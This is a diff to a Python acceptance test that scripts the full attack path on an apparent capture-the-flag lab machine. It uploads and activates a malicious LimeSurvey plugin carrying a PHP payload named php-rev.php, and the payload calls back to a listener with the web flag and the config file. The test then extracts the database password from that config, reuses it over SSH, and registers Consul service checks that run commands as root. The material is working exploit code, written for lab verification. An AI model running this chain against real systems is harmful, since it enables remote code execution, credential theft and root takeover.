@@ -10,8 +10,10 @@ import re
 import sqlite3
 import subprocess
 import tempfile
+import threading
 import time
 import zipfile
+from http.server import BaseHTTPRequestHandler, HTTPServer
 from pathlib import Path
 
 import requests
@@ -19,12 +21,13 @@ import requests
 ROOT = Path(__file__).resolve().parents[3]
 FLAGS = json.loads((ROOT / "labs/heal/flags/releases/0.1.0.json").read_text(encoding="utf-8"))["flags"]
 WORDLIST = Path(__file__).with_name("wordlist.txt")
-FIXTURE = Path(__file__).with_name("fixtures") / "HealProof"
+FIXTURE = Path(__file__).with_name("fixtures") / "Y1LD1R1M"
 
 WEB = "http://heal.ttp"
 API = "http://api.heal.ttp"
 SURVEY = "http://take-survey.heal.ttp"
 SSH_PORT = int(os.environ.get("HEAL_SSH_PORT", "12222"))
+CONTAINER = os.environ.get("HEAL_CONTAINER", "heal-e2e")
 
 
 def require(condition: bool, message: str) -> None:
@@ -65,30 +68,44 @@ def ssh(command: str, password: str) -> str:
     return result.stdout.strip()
 
 
-def register_script_check(check_id: str, args: list[str], password: str) -> str:
-    check = {
-        "ID": check_id,
-        "Name": check_id,
-        "Args": args,
-        "Interval": "2s",
-        "Timeout": "999s",
+def register_service_check(check_id: str, args: list[str], password: str) -> str:
+    service_id = "heal-e2e-" + check_id + "-" + str(time.time_ns())
+    service = {
+        "ID": service_id,
+        "Name": "pwn",
+        "Address": "127.0.0.1",
+        "Port": 80,
+        "Check": {
+            "DeregisterCriticalServiceAfter": "90m",
+            "Args": args,
+            "Interval": "10s",
+            "Timeout": "86400s",
+        },
     }
-    payload = base64.b64encode(json.dumps(check).encode("utf-8")).decode("ascii")
-    remote = (
+    payload = base64.b64encode(json.dumps(service).encode("utf-8")).decode("ascii")
+    register = (
         "printf %s " + payload
         + " | base64 -d | curl -fsS -X PUT "
         + "-H 'Content-Type: application/json' --data-binary @- "
-        + "http://127.0.0.1:8500/v1/agent/check/register >/dev/null"
+        + "'http://127.0.0.1:8500/v1/agent/service/register?replace-existing-checks=true' >/dev/null"
     )
-    ssh(remote, password)
+    ssh(register, password)
 
-    for _ in range(10):
-        checks = json.loads(ssh("curl -fsS http://127.0.0.1:8500/v1/agent/checks", password))
-        result = checks.get(check_id)
-        if result and result.get("Output"):
-            return str(result["Output"]).strip()
-        time.sleep(2)
-    raise AssertionError("Consul did not execute the registered script check")
+    try:
+        for _ in range(16):
+            checks = json.loads(ssh("curl -fsS http://127.0.0.1:8500/v1/agent/checks", password))
+            match = next((item for item in checks.values() if item.get("ServiceID") == service_id), None)
+            if match and match.get("Output"):
+                return str(match["Output"]).strip()
+            time.sleep(2)
+        raise AssertionError("Consul service registration did not execute its Check.Args command")
+    finally:
+        deregister = (
+            "curl -fsS -X PUT http://127.0.0.1:8500/v1/agent/service/deregister/"
+            + service_id + " >/dev/null"
+        )
+        ssh(deregister, password)
+
 
 def main() -> None:
     # Recon starts with the default HTTP host, then follows the business site.
@@ -211,14 +228,44 @@ def main() -> None:
     )
     require(login.status_code == 200, "LimeSurvey administrator authentication failed")
 
-    # Upload and install a benign ZIP extension through LimeSurvey's own
-    # PluginManager. The included php-rev.php is then requested directly,
-    # matching the original machine's PHP file execution behavior.
-    plugin_zip = Path(tempfile.gettempdir()) / "HealProof.zip"
+    # Upload and install the original plugin package through LimeSurvey's
+    # PluginManager, then activate the installed plugin from its real grid row.
+    callback_gateway = subprocess.run(
+        ["docker", "inspect", "--format={{range .NetworkSettings.Networks}}{{.Gateway}}{{end}}", CONTAINER],
+        text=True,
+        capture_output=True,
+        check=True,
+        timeout=15,
+    ).stdout.strip()
+    require(bool(callback_gateway), "Could not determine the Docker bridge gateway")
+
+    received_proofs = []
+
+    class ProofHandler(BaseHTTPRequestHandler):
+        def do_POST(self):
+            length = int(self.headers.get("Content-Length", "0"))
+            received_proofs.append(json.loads(self.rfile.read(length).decode("utf-8")))
+            self.send_response(200)
+            self.end_headers()
+            self.wfile.write(b"ok")
+
+        def log_message(self, format, *args):
+            return
+
+    callback_server = HTTPServer(("0.0.0.0", 0), ProofHandler)
+    callback_port = callback_server.server_address[1]
+    callback_thread = threading.Thread(target=callback_server.serve_forever, daemon=True)
+    callback_thread.start()
+
+    php_payload = (FIXTURE / "php-rev.php").read_text(encoding="utf-8")
+    php_payload = php_payload.replace(
+        "__CALLBACK_URL__",
+        f"http://{callback_gateway}:{callback_port}/",
+    )
+    plugin_zip = Path(tempfile.gettempdir()) / "Y1LD1R1M.zip"
     with zipfile.ZipFile(plugin_zip, "w", zipfile.ZIP_DEFLATED) as archive:
-        archive.write(FIXTURE / "config.xml", "HealProof/config.xml")
-        archive.write(FIXTURE / "HealProof.php", "HealProof/HealProof.php")
-        archive.write(FIXTURE / "php-rev.php", "HealProof/php-rev.php")
+        archive.write(FIXTURE / "config.xml", "config.xml")
+        archive.writestr("php-rev.php", php_payload)
 
     manager_url = SURVEY + "/index.php/admin/pluginmanager?sa=index"
     manager = survey_session.get(manager_url, timeout=30)
@@ -230,39 +277,80 @@ def main() -> None:
                 "lid": "$lid",
                 "action": "templateupload",
             },
-            files={"the_file": ("HealProof.zip", plugin_file, "application/zip")},
+            files={"the_file": ("Y1LD1R1M.zip", plugin_file, "application/zip")},
             allow_redirects=True,
             timeout=60,
         )
-    require(upload.status_code == 200, "LimeSurvey rejected the plugin ZIP upload")
+    require(upload.status_code == 200, "LimeSurvey rejected the original-style plugin ZIP upload")
 
     confirm = survey_session.get(
         SURVEY + "/index.php/admin/pluginmanager?sa=uploadConfirm",
         timeout=30,
     )
-    require("HealProof" in confirm.text, "LimeSurvey did not parse the uploaded plugin metadata")
+    require("Y1LD1R1M" in confirm.text, "LimeSurvey did not parse the original plugin metadata")
 
+    install_page = survey_session.get(
+        SURVEY + "/index.php/admin/pluginmanager?sa=installUploadedPlugin",
+        timeout=30,
+    )
     install = survey_session.post(
         SURVEY + "/index.php/admin/pluginmanager?sa=installUploadedPlugin",
         data={
-            "YII_CSRF_TOKEN": csrf_token(confirm.text),
+            "YII_CSRF_TOKEN": csrf_token(install_page.text),
             "isUpdate": "false",
         },
         allow_redirects=True,
         timeout=60,
     )
-    require(install.status_code == 200, "LimeSurvey plugin installation failed")
+    require(install.status_code == 200, "LimeSurvey plugin installation request failed")
 
-    php_endpoint = SURVEY + "/upload/plugins/HealProof/php-rev.php"
-    proof_response = requests.get(php_endpoint, timeout=20)
-    require(proof_response.status_code == 200, "Installed php-rev.php was not directly reachable")
-    proof = proof_response.json()
+    manager = survey_session.get(manager_url, timeout=30)
+    plugin_row = re.search(
+        r"<tr\\b[^>]*data-id=[\"'](\\d+)[\"'][^>]*>.*?Y1LD1R1M.*?</tr>",
+        manager.text,
+        re.I | re.S,
+    )
+    require(plugin_row is not None, "Installed Y1LD1R1M plugin was not present in the PluginManager grid")
+    plugin_id = plugin_row.group(1)
+
+    activation = survey_session.post(
+        SURVEY + "/index.php/admin/pluginmanager?sa=activate",
+        data={
+            "YII_CSRF_TOKEN": csrf_token(manager.text),
+            "pluginId": plugin_id,
+        },
+        allow_redirects=True,
+        timeout=60,
+    )
+    require(activation.status_code == 200, "LimeSurvey plugin activation request failed")
+    manager = survey_session.get(manager_url, timeout=30)
+    active_row = re.search(
+        r"<tr\\b[^>]*data-id=[\"']" + re.escape(plugin_id) + r"[\"'][^>]*>.*?</tr>",
+        manager.text,
+        re.I | re.S,
+    )
+    require(active_row is not None, "Activated plugin row disappeared from PluginManager")
+    require(
+        "ri-checkbox-blank-circle-fill" in active_row.group(0),
+        "LimeSurvey did not mark Y1LD1R1M as active",
+    )
+
+    php_endpoint = SURVEY + "/upload/plugins/Y1LD1R1M/php-rev.php"
+    proof_response = requests.get(php_endpoint, timeout=30)
+    require(proof_response.status_code == 200, "Installed PHP file was not directly reachable")
+    deadline = time.monotonic() + 20
+    while not received_proofs and time.monotonic() < deadline:
+        time.sleep(0.2)
+    callback_server.shutdown()
+    callback_server.server_close()
+    require(bool(received_proofs), "Uploaded PHP file did not call back to the external acceptance client")
+
+    proof = received_proofs[0]
     require(int(proof.get("effective_uid", -1)) == 33, "Uploaded PHP file did not execute as www-data")
-    require(proof.get("web_flag") == FLAGS["web"], "Web flag did not match the release manifest")
-
+    require(proof.get("web_flag", "").strip() == FLAGS["web"], "Web Flag did not match the release manifest")
     config = proof.get("config", "")
-    password_match = re.search(r"'password'\s*=>\s*'([^']+)'", config)
-    require(password_match is not None, "LimeSurvey configuration did not disclose its database credential")
+    password_match = re.search(r"'password'\\s*=>\\s*'([^']+)'", config)
+    require(password_match is not None, "LimeSurvey config was not readable by the www-data PHP process")
     db_password = password_match.group(1)
 
     # The survey database credential is reused by the normal Linux SSH account.
@@ -282,18 +370,13 @@ def main() -> None:
     require(len(base64.b64decode(consul_key, validate=True)) == 32,
             "Consul gossip encryption key was not a valid 32-byte base64 key")
 
-    # The gossip key only protects agent-to-agent gossip; it is not an ACL token.
-    # The original machine's legacy ACL default policy is allow, so the local
-    # Agent API accepts an unauthenticated script-check registration.
-    uid_output = register_script_check(
-        "heal-e2e-uid-check", ["/usr/bin/id", "-u"], db_password
-    )
-    require(uid_output == "0", "Consul script check did not execute with root privileges")
+    # Match the original Consul PoC: register a service with Check.Args,
+    # collect its execution result, and deregister the service afterwards.
+    uid_output = register_service_check("uid", ["/usr/bin/id", "-u"], db_password)
+    require(uid_output == "0", "Consul service registration did not execute as root")
 
-    root_output = register_script_check(
-        "heal-e2e-root-check", ["/bin/cat", "/root/root.txt"], db_password
-    )
-    require(root_output == FLAGS["root"], "Consul script check did not return the Root flag")
+    root_output = register_service_check("root-flag", ["/bin/cat", "/root/root.txt"], db_password)
+    require(root_output == FLAGS["root"], "Consul service registration did not return the Root Flag")
 
     print("PASS: fresh-target Heal path from business reconnaissance through Web, SSH User, and Consul Root.")
     print("PASS: Web/User/Root Flags exactly match the immutable release manifest.")
